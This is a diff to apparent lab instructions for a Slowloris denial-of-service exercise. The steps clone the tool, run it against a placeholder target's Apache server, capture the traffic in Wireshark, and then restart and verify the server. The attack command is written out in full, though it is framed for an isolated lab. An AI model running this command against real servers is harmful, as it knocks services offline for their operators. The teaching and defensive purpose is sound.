@@ -11,21 +11,24 @@ sudo ss -lntp
 
 # Terminal 2
 sudo wireshark
-# Save baseline capture as before.pcapng
+# Start capture and save baseline as before.pcapng
 
 # Terminal 1
 git clone https://github.com/gkbrk/slowloris.git
 cd slowloris
 python3 slowloris.py --help
 
-# Terminal 1 — run attack (20 sockets, 15 s sleep, port 80)
+# Terminal 1 — run attack against your isolated lab
 python3 slowloris.py TARGET_IP -p 80 -s 20 --sleeptime 15
 # Stop with Ctrl+C
 
-# Terminal 2 — capture during.pcapng and after.pcapng; compare response, connections, server status, packets
+# Terminal 2
+# Capture during.pcapng and after.pcapng
+# Compare before, during and after traffic in Wireshark
 
 # Terminal 1 — recovery
 sudo systemctl restart apache2
+sudo systemctl status apache2
 ss -tan
 curl -I http://TARGET_IP/
 # Expected after recovery: port 80 listening; HTTP/1.1 200 OK
